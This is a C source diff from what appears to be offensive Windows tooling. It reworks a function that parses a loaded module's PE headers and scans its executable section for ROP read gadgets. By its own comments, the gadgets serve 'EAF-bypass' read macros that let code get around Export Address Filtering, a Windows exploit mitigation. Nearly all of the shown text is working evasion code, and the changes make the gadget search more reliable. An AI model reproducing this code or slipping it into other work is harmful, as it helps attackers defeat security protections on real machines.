@@ -5,15 +5,8 @@
 #include "DbgMacros.h"
 #include "ReadThroughGadgets.h"
 
-#ifndef BUFFER_SIZE_512
-#define BUFFER_SIZE_512                 512
-#endif 
-#ifndef BUFFER_SIZE_4096
-#define BUFFER_SIZE_4096                4096
-#endif 
-
 //
-// Scans a module's .text section for ROP-style read gadgets and installs them
+// Scans a module's executable section for ROP-style read gadgets and installs them
 // for use by the EAF-bypass read macros (ReadQwordViaGadget, etc.).
 //
 // Locates three gadget shapes: 8/4/2-byte reads & accepting either [rax] or [rcx]
@@ -22,7 +15,7 @@
 // The QWORD gadget is mandatory; DWORD and WORD gadgets are optional (the caller
 // can fall back to QWORD reads with masking if needed).
 //
-BOOL InitializeUnguardGadget(IN HMODULE hModule, IN OPTIONAL DWORD dwBufferSizeToScan) 
+BOOL InitializeUnguardGadget(IN HMODULE hModule)
 {
 #define READ_GADGET_STUB_QWORD      0xC3008B48      // 48 8B 00 C3  |    mov rax, [rax]; ret
 #define READ_GADGET_STUB_DWORD      0xC3008B        // 8B 00 C3     |    mov eax, [rax]; ret
@@ -32,48 +25,59 @@ BOOL InitializeUnguardGadget(IN HMODULE hModule, IN OPTIONAL DWORD dwBufferSizeT
 #define READ_GADGET_STUB_DWORD_ALT  0xC3018B        // 8B 01 C3     |    mov eax, [rcx]; ret
 #define READ_GADGET_STUB_WORD_ALT   0xC301B70F      // 0F B7 01 C3  |    movzx eax, word [rcx]; ret
 
+    PIMAGE_DOS_HEADER       pDosHeader      = (PIMAGE_DOS_HEADER)hModule;
+    PIMAGE_NT_HEADERS       pNtHeaders      = NULL;
+    PIMAGE_SECTION_HEADER   pSection        = NULL;
+    ULONG_PTR               uTextStart      = 0,
+                            uQwordGadget    = 0,
+                            uDwordGadget    = 0,
+                            uWordGadget     = 0;
+    SIZE_T                  cbText          = 0,
+                            i               = 0;
+
     if (!hModule) return FALSE;
 
-    // Skip the PE headers (first 4096 bytes) and scan into what's typically .text
-    ULONG_PTR   uModuleTextSection      = (ULONG_PTR)hModule + BUFFER_SIZE_4096;
-    ULONG_PTR   uQwordGadget            = 0x00;
-    ULONG_PTR   uDwordGadget            = 0x00;
-    ULONG_PTR   uWordGadget             = 0x00;
-    // Default scan window: 4096 * 512 = 2 MB (large enough to cover most module .text sections)
-    DWORD       dwBuffSizeToScan        = dwBufferSizeToScan ? dwBufferSizeToScan : (BUFFER_SIZE_4096 * BUFFER_SIZE_512);
+    // Scan range: the first executable section (SizeOfRawData); no executable section -> the whole image
+    pNtHeaders = (PIMAGE_NT_HEADERS)((PBYTE)hModule + pDosHeader->e_lfanew);
+    if (pDosHeader->e_magic != IMAGE_DOS_SIGNATURE || pNtHeaders->Signature != IMAGE_NT_SIGNATURE)
+        return FALSE;
 
-    // Byte-by-byte signature search across the scan window
-    for (DWORD i = 0; i < dwBuffSizeToScan; i++)
+    uTextStart = (ULONG_PTR)hModule;
+    cbText     = pNtHeaders->OptionalHeader.SizeOfImage;
+    pSection   = IMAGE_FIRST_SECTION(pNtHeaders);
+
+    for (WORD wIdx = 0; wIdx < pNtHeaders->FileHeader.NumberOfSections; wIdx++, pSection++)
     {
-        // Guard against unmapped pages within the module 
-        if (!IsBadReadPtr((PVOID)(uModuleTextSection + i), sizeof(DWORD)))
+        if (pSection->Characteristics & IMAGE_SCN_MEM_EXECUTE)
         {
-            DWORD dwStub = *(DWORD*)(uModuleTextSection + i);
-
-            // QWORD gadget: full 4-byte match since the stub is exactly 4 bytes
-            if (!uQwordGadget && (dwStub == READ_GADGET_STUB_QWORD || dwStub == READ_GADGET_STUB_QWORD_ALT))
-                uQwordGadget = uModuleTextSection + i;
-            
-            // DWORD gadget: stub is only 3 bytes, so mask off the high byte before comparing
-            else if (!uDwordGadget && ((dwStub & 0x00FFFFFF) == READ_GADGET_STUB_DWORD || (dwStub & 0x00FFFFFF) == READ_GADGET_STUB_DWORD_ALT))
-                uDwordGadget = uModuleTextSection + i;
-            
-            // WORD gadget: full 4-byte match (movzx + ret = 4 bytes)
-            else if (!uWordGadget && (dwStub == READ_GADGET_STUB_WORD || dwStub == READ_GADGET_STUB_WORD_ALT))
-                uWordGadget = uModuleTextSection + i;
-
-            // Early exit once all three gadget sizes have been located
-            if (uQwordGadget && uDwordGadget && uWordGadget)
-                break;
+            uTextStart = (ULONG_PTR)hModule + pSection->VirtualAddress;
+            cbText     = pSection->SizeOfRawData ? pSection->SizeOfRawData : pSection->Misc.VirtualSize;
+            break;
         }
     }
-        
-    /*
-    DBG("[v] uQwordGadget: 0x%p %s", uQwordGadget, uQwordGadget ? ((*(DWORD*)uQwordGadget == READ_GADGET_STUB_QWORD) ? "[rax]" : "[rcx]") : "");
-    DBG("[v] uDwordGadget: 0x%p %s", uDwordGadget, uDwordGadget ? (((*(DWORD*)uDwordGadget & 0x00FFFFFF) == READ_GADGET_STUB_DWORD) ? "[rax]" : "[rcx]") : "");
-    DBG("[v] uWordGadget: 0x%p %s", uWordGadget, uWordGadget ? ((*(DWORD*)uWordGadget == READ_GADGET_STUB_WORD) ? "[rax]" : "[rcx]") : "");
-    */
-   
+
+    // Byte-by-byte signature search across the scan window (the last 3 bytes cannot hold a DWORD gadget)
+    for (i = 0; i + sizeof(DWORD) <= cbText; i++)
+    {
+        DWORD dwStub = *(DWORD*)(uTextStart + i);
+
+        // QWORD gadget: full 4-byte match since the stub is exactly 4 bytes
+        if (!uQwordGadget && (dwStub == READ_GADGET_STUB_QWORD || dwStub == READ_GADGET_STUB_QWORD_ALT))
+            uQwordGadget = uTextStart + i;
+
+        // DWORD gadget: stub is only 3 bytes, so mask off the high byte before comparing
+        else if (!uDwordGadget && ((dwStub & 0x00FFFFFF) == READ_GADGET_STUB_DWORD || (dwStub & 0x00FFFFFF) == READ_GADGET_STUB_DWORD_ALT))
+            uDwordGadget = uTextStart + i;
+
+        // WORD gadget: full 4-byte match (movzx + ret = 4 bytes)
+        else if (!uWordGadget && (dwStub == READ_GADGET_STUB_WORD || dwStub == READ_GADGET_STUB_WORD_ALT))
+            uWordGadget = uTextStart + i;
+
+        // Early exit once all three gadget sizes have been located
+        if (uQwordGadget && uDwordGadget && uWordGadget)
+            break;
+    }
+
 #undef READ_GADGET_STUB_QWORD
 #undef READ_GADGET_STUB_DWORD
 #undef READ_GADGET_STUB_WORD
